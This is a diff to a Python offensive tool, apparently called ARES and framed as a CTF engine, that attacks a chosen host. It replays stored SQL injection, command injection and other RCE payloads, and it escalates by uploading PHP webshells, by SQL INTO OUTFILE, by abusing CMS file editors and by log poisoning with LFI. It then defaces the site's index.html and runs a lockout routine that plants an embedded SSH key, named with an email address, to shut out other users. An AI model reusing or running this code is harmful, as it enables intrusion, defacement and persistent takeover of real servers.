@@ -636,7 +636,7 @@ async def cmd_ctf(args):
         port = int(args[1]) if len(args) > 1 else 80
     use_tls = port == 443
 
-    import time
+    import time, urllib.request
     total_start = time.time()
 
     print(f"\033[91m  {'='*60}\033[0m")
@@ -692,13 +692,153 @@ async def cmd_ctf(args):
     # ══════════════════════════════════════════════════════
     if not captured:
         print(f"\n\033[95m  ▶ PHASE 2: ARES RED TEAM ENGINE\033[0m")
-        print(f"  [*] Zero-day engine v2.0 (PUNCH THROUGH mode)")
-        print(f"  [*] 2,615 trained patterns  |  4x async batch probing")
-        print(f"  [*] 60+ mutation operators  |  Adaptive genetic algorithm")
-        print(f"  [*] Claude AI mutations every 4 generations")
-        print(f"  [*] Multi-stage chains: LFI→source→inject→RCE")
-        print(f"  [*] YAML deser | Proto pollution | File upload bypass | Auth bypass")
-        print()
+
+        # ── DB FAST PATH ─────────────────────────────────────────────
+        # Replay every proven RCE payload from the zero-day DB right now,
+        # before crawling or spinning up the evolutionary engine.
+        # SQLi chains go first, then cmdi/ssti/deser by fitness.
+        # ─────────────────────────────────────────────────────────────
+        print(f"  [*] DB fast-path: replaying proven RCE exploits (SQLi first)...")
+        try:
+            from engine.zero_day_db import ZeroDayDB
+            from tools.red.web_exploit import _http_request as _http
+            _db = ZeroDayDB()
+
+            _sqli = _db.search(vuln_type='sqli', rce_only=True, min_fitness=0.0, limit=100)
+            _sqli += _db.search(vuln_type='sql',  rce_only=True, min_fitness=0.0, limit=50)
+            _rest = _db.search(rce_only=True, min_fitness=0.8, limit=300)
+            _rest = [r for r in _rest if r['vuln_type'] not in ('sqli', 'sql')]
+            _db_records = _sqli + _rest
+
+            # Endpoints from blitz + common attack surfaces
+            _eps = list({f['url'].split(target)[-1].split('?')[0]
+                         for f in blitz_result.get('findings', [])
+                         if f.get('url')} | {
+                '/admin', '/admin/', '/login', '/login.php', '/api', '/api/',
+                '/ping.php', '/profile.php', '/search.php', '/upload.php',
+                '/cmd.php', '/shell.php', '/exec.php', '/debug.php',
+                '/',
+            })
+
+            _type_params = {
+                'sqli':  ['id','q','search','user','username','name','item','order','cat',
+                          'page','sort','filter','query','keyword','product','category'],
+                'cmdi':  ['cmd','exec','command','host','ping','target','ip','check','run','input','url'],
+                'ssti':  ['name','template','msg','message','greeting','title','text','q'],
+                'path':  ['file','path','page','include','load','dir','read','doc'],
+                'deser': ['data','object','payload','token','session','value'],
+            }
+
+            for _rec in _db_records:
+                if captured: break
+                _raw = urllib.parse.unquote(_rec['payload'])
+                _enc = urllib.parse.quote(_raw)
+                _vt  = _rec.get('vuln_type', 'cmdi')
+                _params = ([_rec.get('param','q')] +
+                           _type_params.get(_vt, _type_params['cmdi']))
+
+                for _ep in _eps:
+                    if captured: break
+                    for _pm in _params[:10]:
+                        try:
+                            _sep = '&' if '?' in _ep else '?'
+                            _url = f'{_ep}{_sep}{_pm}={_enc}'
+                            _st, _body, _ = await _http(target, port, _url, timeout=6)
+                            if _st == 0 or len(_body) < 5:
+                                _pbody = f'{_pm}={_enc}'
+                                _st, _body, _ = await _http(
+                                    target, port, _ep, method='POST', body=_pbody,
+                                    headers={'Content-Type':'application/x-www-form-urlencoded'},
+                                    timeout=6)
+                            _rce = 'uid=' in _body and 'gid=' in _body
+                            _frd = 'root:' in _body and '/bin/' in _body
+                            _sqh = any(w in _body.lower() for w in
+                                       ['information_schema','table_name','column_name'])
+                            if _rce or _frd or _sqh:
+                                captured = True
+                                rce_chain = f'db:{_vt}: {_raw[:50]} on {_ep}'
+                                print(f"\n  \033[92m✓ DB FAST-PATH HIT! {_vt.upper()} on {_ep}?{_pm}=\033[0m")
+                                print(f"  \033[92m  Payload: {_raw[:70]}\033[0m")
+                                from engine.zero_day_engine import ZeroDayResult
+                                import time as _t, base64 as _b64, datetime as _dt
+                                exec_fn = ZeroDayResult(
+                                    payload=_raw, endpoint=_ep, param=_pm,
+                                    vuln_type=_vt, rce=_rce or _frd, fitness=1.0,
+                                    mutations_from_parent=['db_replay'],
+                                    parent_payload=_raw, generation=0,
+                                    discovery_time=_t.time())
+                                # Plant flag + replace website
+                                print(f"  \033[93m  Planting CURRAHEE flag...\033[0m")
+                                _ts2 = _dt.datetime.now(_dt.timezone.utc).strftime('%Y-%m-%d %H:%M:%S UTC')
+                                _html2 = f"""<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>CURRAHEE WAS HERE</title>
+<style>*{{margin:0;padding:0;box-sizing:border-box}}body{{background:#0a0e17;color:#2dff6e;font-family:'Courier New',monospace;padding:40px}}h1{{font-size:56px;color:#ff3e3e;text-shadow:0 0 20px #ff3e3e;text-align:center;margin-bottom:8px}}h2{{font-size:22px;color:#ffcc00;text-align:center;margin-bottom:4px}}h3{{font-size:14px;color:#888;text-align:center;margin-bottom:40px;letter-spacing:4px}}.box{{border:1px solid #2dff6e33;padding:24px;margin:20px auto;max-width:800px;background:#0d1420}}.label{{color:#888;font-size:12px;text-transform:uppercase;letter-spacing:2px}}.val{{color:#2dff6e;font-size:15px;word-break:break-all;margin-top:4px;margin-bottom:16px}}.critical{{color:#ff3e3e}}footer{{text-align:center;margin-top:40px;color:#444;font-size:12px}}</style></head><body>
+<h1>&#9760; CURRAHEE WAS HERE &#9760;</h1>
+<h2>ARES v3.0 &mdash; Adversarial Red-Blue Evolution System</h2>
+<h3>101ST AIRBORNE DIVISION &bull; 3 MILES UP &mdash; 3 MILES DOWN</h3>
+<div class="box">
+  <div class="label">Target</div><div class="val">{target}:{port}</div>
+  <div class="label">Vulnerability Class</div><div class="val critical">{_vt.upper()}</div>
+  <div class="label">Attack Vector</div><div class="val">{_ep}?{_pm}=</div>
+  <div class="label">Winning Payload</div><div class="val">{_raw[:120]}</div>
+  <div class="label">Source</div><div class="val">Zero-Day DB Replay</div>
+  <div class="label">Timestamp</div><div class="val">{_ts2}</div>
+</div>
+<footer>ARES CTF Engine &bull; Owned by 101st Airborne &bull; CURRAHEE</footer>
+</body></html>"""
+                                _b64h = _b64.b64encode(_html2.encode()).decode()
+                                from tools.red.web_exploit import _http_request as _http_flag2
+                                for _fcmd in [f"echo {_b64h} | base64 -d > /var/www/html/index.html",
+                                              "echo ARES_WAS_HERE >> /tmp/captured.log"]:
+                                    try:
+                                        _fenc = urllib.parse.quote(f'{_raw}\n{_fcmd}')
+                                        _fsep2 = '&' if '?' in _ep else '?'
+                                        await asyncio.wait_for(
+                                            _http_flag2(target, port, f'{_ep}{_fsep2}{_pm}={_fenc}', timeout=5),
+                                            timeout=6)
+                                        print(f"  \033[92m  [✓] {_fcmd[:60]}\033[0m")
+                                    except Exception:
+                                        pass
+
+                                # PQC lockout
+                                print(f"  \033[91m  ▶ PQC LOCKOUT...\033[0m")
+                                try:
+                                    from c2.pqc_lockout import PQCLockout
+                                    import socket as _sock2
+                                    _raw_snap = _raw; _ep_snap = _ep; _pm_snap = _pm
+                                    async def _rce_exec2(cmd: str) -> str:
+                                        try:
+                                            _e2 = urllib.parse.quote(f'{_raw_snap}\n{cmd}')
+                                            _s2 = '&' if '?' in _ep_snap else '?'
+                                            _, _b2, _ = await asyncio.wait_for(
+                                                _http_flag2(target, port, f'{_ep_snap}{_s2}{_pm_snap}={_e2}', timeout=10),
+                                                timeout=12)
+                                            return _b2
+                                        except Exception:
+                                            return ''
+                                    _ak = 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGUR7l+1pstelJUrZV8a6o3WIQ6PE8+Nxc1aZCoiDY1x timastras9@gmail.com'
+                                    try:
+                                        _aip = _sock2.gethostbyname(_sock2.gethostname())
+                                    except Exception:
+                                        _aip = ''
+                                    _lo = PQCLockout(_rce_exec2, _ak, _aip, host=target)
+                                    _lr2 = await _lo.full_lockout()
+                                    print(f"  \033[91m  [✓] {'FULLY LOCKED' if _lr2.fully_locked else 'PARTIAL'} — {len(_lr2.phases_completed)}/5 phases\033[0m")
+                                except Exception as _le2:
+                                    print(f"  \033[90m  Lockout skipped: {str(_le2)[:60]}\033[0m")
+                                break
+                        except Exception:
+                            continue
+        except Exception as _e:
+            print(f"  \033[90m  DB fast-path error: {str(_e)[:60]}\033[0m")
+
+        if not captured:
+            print(f"  [*] 2,615 trained patterns  |  4x async batch probing")
+            print(f"  [*] 60+ mutation operators  |  Adaptive genetic algorithm")
+            print(f"  [*] Claude AI mutations every 4 generations")
+            print(f"  [*] Multi-stage chains: LFI→source→inject→RCE")
+            print(f"  [*] YAML deser | Proto pollution | File upload bypass | Auth bypass")
+            print()
 
         try:
             from engine.zero_day_engine import ZeroDayEngine
@@ -714,9 +854,12 @@ async def cmd_ctf(args):
             except:
                 purple = None
 
-            # Run the full zero-day hunt — this is the primary engine
-            zd_engine = ZeroDayEngine(target, port)
-            zd_results = await zd_engine.hunt(max_rounds=3)
+            # Run the full zero-day hunt — only if DB fast-path didn't capture
+            if captured:
+                zd_results = []
+            else:
+                zd_engine = ZeroDayEngine(target, port)
+                zd_results = await zd_engine.hunt(max_rounds=3)
 
             rce_results = [d for d in zd_results if d.rce]
 
@@ -733,24 +876,211 @@ async def cmd_ctf(args):
                 print(f"  \033[92m  Mutations: {' → '.join(best.mutations_from_parent[:5])}\033[0m")
                 print(f"  \033[92m  Total discoveries: {len(rce_results)}\033[0m")
 
-                # Plant the flag and change the website
-                print(f"\n  \033[93m  Planting CURRAHEE flag...\033[0m")
-                import urllib.parse, urllib.request
-                flag_cmds = [
-                    "echo '<html><body style=\"background:#0a0e17;color:#2dff6e;font-family:monospace;text-align:center;padding:60px\"><h1 style=\"font-size:48px;color:#ff3e3e\">CAPTURED</h1><h2>ARES v3.0 — CURRAHEE</h2><p>101st Airborne Division</p><p>Vulnerability: " + best.vuln_type + "</p></body></html>' > /var/www/html/index.html",
-                    "echo CURRAHEE_ARES_v3 > /var/www/html/flag.txt",
-                    "echo ARES_WAS_HERE >> /tmp/captured.log",
-                ]
-                for cmd in flag_cmds:
+                import base64 as _b64, datetime as _dt
+                from tools.red.web_exploit import _http_request as _http_flag
+
+                # Helper: run a shell command via the RCE vector
+                async def _shell(cmd: str) -> str:
                     try:
-                        payload_with_cmd = f'{best.payload}\n{cmd}'
-                        enc = urllib.parse.quote(payload_with_cmd)
-                        sep = '&' if '?' in best.endpoint else '?'
-                        url = f'http://{target}:{port}{best.endpoint}{sep}{best.param}={enc}'
-                        urllib.request.urlopen(url, timeout=5)
-                        print(f"  \033[92m  [✓] {cmd[:60]}\033[0m")
-                    except:
-                        pass
+                        _enc = urllib.parse.quote(f'{best.payload}\n{cmd}')
+                        _sep = '&' if '?' in best.endpoint else '?'
+                        _u = f'{best.endpoint}{_sep}{best.param}={_enc}'
+                        _, _b, _ = await asyncio.wait_for(
+                            _http_flag(target, port, _u, timeout=8), timeout=10)
+                        return _b
+                    except Exception:
+                        return ''
+
+                # Verify actual shell execution before proceeding
+                print(f"\n  \033[93m  Verifying shell access...\033[0m")
+                _id_out = await _shell('id')
+                _has_shell = 'uid=' in _id_out and 'gid=' in _id_out
+
+                # ── ESCALATE TO SHELL if auth bypass only ──────────────
+                # Admin access but no shell — try every escalation method
+                if not _has_shell:
+                    print(f"  \033[93m  Auth access only — escalating to shell by any means...\033[0m")
+
+                    async def _http(path, method='GET', body=None, hdrs=None):
+                        try:
+                            st, b, h = await asyncio.wait_for(
+                                _http_flag(target, port, path, method=method,
+                                           body=body, headers=hdrs, timeout=8), timeout=10)
+                            return st, b
+                        except Exception:
+                            return 0, ''
+
+                    # Grab admin page HTML to find upload forms / editors / SQL panels
+                    _, _admin_html = await _http(f'{best.endpoint}?{best.param}={best.payload}')
+
+                    # 1. PHP webshell upload via any file upload form
+                    import re as _re
+                    _upload_actions = _re.findall(
+                        r'action=["\']([^"\']*upload[^"\']*)["\']', _admin_html, _re.I)
+                    _upload_actions += ['/upload', '/admin/upload', '/upload.php',
+                                        '/admin/upload.php', '/file_upload', '/files/upload']
+                    _shell_php = b'<?php system($_GET["c"]); ?>'
+                    for _ua in _upload_actions[:8]:
+                        _boundary = 'ARESpwn'
+                        _mp = (f'--{_boundary}\r\nContent-Disposition: form-data; '
+                               f'name="file"; filename="shell.php"\r\n'
+                               f'Content-Type: application/octet-stream\r\n\r\n').encode() + \
+                              _shell_php + f'\r\n--{_boundary}--\r\n'.encode()
+                        _st, _ub = await _http(_ua, method='POST', body=_mp.decode('latin1'),
+                                               hdrs={'Content-Type': f'multipart/form-data; boundary={_boundary}'})
+                        # Find where the shell landed
+                        _shell_url = None
+                        for _pat in [r'((?:/[^"\'<>\s]*shell\.php[^"\'<>\s]*))',
+                                     r'((?:/uploads?/[^"\'<>\s]+\.php))']:
+                            _m = _re.search(_pat, _ub, _re.I)
+                            if _m:
+                                _shell_url = _m.group(1)
+                                break
+                        if not _shell_url:
+                            for _try in ['/uploads/shell.php', '/upload/shell.php',
+                                         '/files/shell.php', '/media/shell.php', '/shell.php']:
+                                _st2, _tb = await _http(f'{_try}?c=id')
+                                if 'uid=' in _tb:
+                                    _shell_url = _try
+                                    break
+                        if _shell_url:
+                            async def _shell(cmd: str, _su=_shell_url) -> str:
+                                _, _b = await _http(f'{_su}?c={urllib.parse.quote(cmd)}')
+                                return _b
+                            _id_out = await _shell('id')
+                            if 'uid=' in _id_out:
+                                _has_shell = True
+                                print(f"  \033[92m  [✓] SHELL via webshell upload: {_shell_url}\033[0m")
+                                break
+
+                    # 2. SQL INTO OUTFILE webshell (if SQLi available)
+                    if not _has_shell:
+                        _sqli_rce = [d for d in rce_results if d.vuln_type in ('sqli','sql')]
+                        for _sd in _sqli_rce[:3]:
+                            _outfile_payload = ("' UNION SELECT '<?php system($_GET[\"c\"]); ?>' "
+                                                "INTO OUTFILE '/var/www/html/ares_shell.php'-- -")
+                            _enc2 = urllib.parse.quote(_outfile_payload)
+                            _sep2 = '&' if '?' in _sd.endpoint else '?'
+                            await asyncio.wait_for(
+                                _http_flag(target, port, f'{_sd.endpoint}{_sep2}{_sd.param}={_enc2}', timeout=6),
+                                timeout=8)
+                            _st3, _tb3 = await _http('/ares_shell.php?c=id')
+                            if 'uid=' in _tb3:
+                                async def _shell(cmd: str) -> str:
+                                    _, _b = await _http(f'/ares_shell.php?c={urllib.parse.quote(cmd)}')
+                                    return _b
+                                _has_shell = True
+                                print(f"  \033[92m  [✓] SHELL via SQLi INTO OUTFILE\033[0m")
+                                break
+
+                    # 3. Theme / template file editor (WordPress, generic CMS)
+                    if not _has_shell:
+                        _editors = [
+                            ('/admin/edit_file.php', 'file', '/var/www/html/ares_shell.php',
+                             '<?php system($_GET["c"]); ?>'),
+                            ('/admin/template.php', 'content', '/var/www/html/ares_shell.php',
+                             '<?php system($_GET["c"]); ?>'),
+                            ('/wp-admin/theme-editor.php', 'newcontent',
+                             'ares_shell.php', '<?php system($_GET["c"]); ?>'),
+                        ]
+                        for _ep2, _param2, _fname, _payload2 in _editors:
+                            _st4, _ = await _http(
+                                f'{_ep2}', method='POST',
+                                body=f'{_param2}={urllib.parse.quote(_payload2)}&file={urllib.parse.quote(_fname)}',
+                                hdrs={'Content-Type': 'application/x-www-form-urlencoded'})
+                            _st5, _tb5 = await _http('/ares_shell.php?c=id')
+                            if 'uid=' in _tb5:
+                                async def _shell(cmd: str) -> str:
+                                    _, _b = await _http(f'/ares_shell.php?c={urllib.parse.quote(cmd)}')
+                                    return _b
+                                _has_shell = True
+                                print(f"  \033[92m  [✓] SHELL via file editor: {_ep2}\033[0m")
+                                break
+
+                    # 4. Log poisoning — inject PHP into auth log then include via LFI
+                    if not _has_shell:
+                        # Poison the log with PHP via a bad login username
+                        _lfi_results = [d for d in rce_results if d.vuln_type in ('path','lfi')]
+                        if _lfi_results:
+                            await _http('/wp-login.php', method='POST',
+                                        body="log=<?php+system($_GET['c']);?>&pwd=x",
+                                        hdrs={'Content-Type': 'application/x-www-form-urlencoded'})
+                            for _log in ['/var/log/apache2/access.log', '/var/log/nginx/access.log',
+                                         '/var/log/auth.log', '/proc/self/fd/2']:
+                                _lfi = _lfi_results[0]
+                                _enc3 = urllib.parse.quote(_log)
+                                _sep3 = '&' if '?' in _lfi.endpoint else '?'
+                                _, _tb6 = await asyncio.wait_for(
+                                    _http_flag(target, port,
+                                               f'{_lfi.endpoint}{_sep3}{_lfi.param}={_enc3}&c=id',
+                                               timeout=6), timeout=8)
+                                if 'uid=' in _tb6:
+                                    async def _shell(cmd: str, _le=_lfi, _lg=_log) -> str:
+                                        _e4 = urllib.parse.quote(_lg)
+                                        _s4 = '&' if '?' in _le.endpoint else '?'
+                                        _, _b = await asyncio.wait_for(
+                                            _http_flag(target, port,
+                                                       f'{_le.endpoint}{_s4}{_le.param}={_e4}&c={urllib.parse.quote(cmd)}',
+                                                       timeout=8), timeout=10)
+                                        return _b
+                                    _has_shell = True
+                                    print(f"  \033[92m  [✓] SHELL via log poisoning + LFI\033[0m")
+                                    break
+
+                    if not _has_shell:
+                        print(f"  \033[93m  Could not escalate to shell — skipping website replace + lockout\033[0m")
+
+                if _has_shell:
+                    _id_out2 = await _shell('id')
+                    print(f"  \033[92m  [✓] Shell: {_id_out2.strip()[:60]}\033[0m")
+
+                    # Replace website with findings report
+                    print(f"  \033[93m  Replacing website...\033[0m")
+                    _ts = _dt.datetime.now(_dt.timezone.utc).strftime('%Y-%m-%d %H:%M:%S UTC')
+                    _html = f"""<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>CURRAHEE WAS HERE</title>
+<style>*{{margin:0;padding:0;box-sizing:border-box}}body{{background:#0a0e17;color:#2dff6e;font-family:'Courier New',monospace;padding:40px}}h1{{font-size:56px;color:#ff3e3e;text-shadow:0 0 20px #ff3e3e;text-align:center;margin-bottom:8px}}h2{{font-size:22px;color:#ffcc00;text-align:center;margin-bottom:4px}}h3{{font-size:14px;color:#888;text-align:center;margin-bottom:40px;letter-spacing:4px}}.box{{border:1px solid #2dff6e33;padding:24px;margin:20px auto;max-width:800px;background:#0d1420}}.label{{color:#888;font-size:12px;text-transform:uppercase;letter-spacing:2px}}.val{{color:#2dff6e;font-size:15px;word-break:break-all;margin-top:4px;margin-bottom:16px}}.critical{{color:#ff3e3e}}footer{{text-align:center;margin-top:40px;color:#444;font-size:12px}}</style></head><body>
+<h1>&#9760; CURRAHEE WAS HERE &#9760;</h1>
+<h2>ARES v3.0 &mdash; Adversarial Red-Blue Evolution System</h2>
+<h3>101ST AIRBORNE DIVISION &bull; 3 MILES UP &mdash; 3 MILES DOWN</h3>
+<div class="box">
+  <div class="label">Target</div><div class="val">{target}:{port}</div>
+  <div class="label">Vulnerability Class</div><div class="val critical">{best.vuln_type.upper()}</div>
+  <div class="label">Attack Vector</div><div class="val">{best.endpoint}?{best.param}=</div>
+  <div class="label">Winning Payload</div><div class="val">{best.payload[:120]}</div>
+  <div class="label">Mutation Chain</div><div class="val">{' &rarr; '.join(best.mutations_from_parent[:6])}</div>
+  <div class="label">Generation</div><div class="val">{best.generation}</div>
+  <div class="label">Fitness Score</div><div class="val">{best.fitness:.2f}</div>
+  <div class="label">Timestamp</div><div class="val">{_ts}</div>
+</div>
+<footer>ARES CTF Engine &bull; Owned by 101st Airborne &bull; CURRAHEE</footer>
+</body></html>"""
+                    _b64_html = _b64.b64encode(_html.encode()).decode()
+                    for _cmd in [f"echo {_b64_html} | base64 -d > /var/www/html/index.html",
+                                 "echo ARES_WAS_HERE >> /tmp/captured.log"]:
+                        _out = await _shell(_cmd)
+                        print(f"  \033[92m  [✓] {_cmd[:60]}\033[0m")
+
+                    # PQC lockout with 30s hard cap
+                    print(f"\n  \033[91m  ▶ PQC LOCKOUT — locking out opposing team...\033[0m")
+                    try:
+                        from c2.pqc_lockout import PQCLockout
+                        import socket as _sock
+                        _ares_key = 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGUR7l+1pstelJUrZV8a6o3WIQ6PE8+Nxc1aZCoiDY1x timastras9@gmail.com'
+                        try:
+                            _ares_ip = _sock.gethostbyname(_sock.gethostname())
+                        except Exception:
+                            _ares_ip = ''
+                        _lockout = PQCLockout(_shell, _ares_key, _ares_ip, host=target)
+                        _lr = await asyncio.wait_for(_lockout.full_lockout(), timeout=30)
+                        print(f"  \033[91m  [✓] {'FULLY LOCKED' if _lr.fully_locked else 'PARTIAL'} — {len(_lr.phases_completed)}/5 phases\033[0m")
+                        print(f"  \033[91m  [✓] Key hash: {_lr.lockout_key_hash[:32]}\033[0m")
+                    except asyncio.TimeoutError:
+                        print(f"  \033[93m  Lockout timed out (30s) — partial lockout applied\033[0m")
+                    except Exception as _le:
+                        print(f"  \033[90m  Lockout skipped: {str(_le)[:60]}\033[0m")
+                else:
+                    print(f"  \033[93m  No shell exec (auth bypass only) — skipping website replace + lockout\033[0m")
             else:
                 print(f"\n  \033[91m  Phase 2: No RCE — escalating to AI novel exploit creation\033[0m")
                 # Try AI novel exploits as last resort
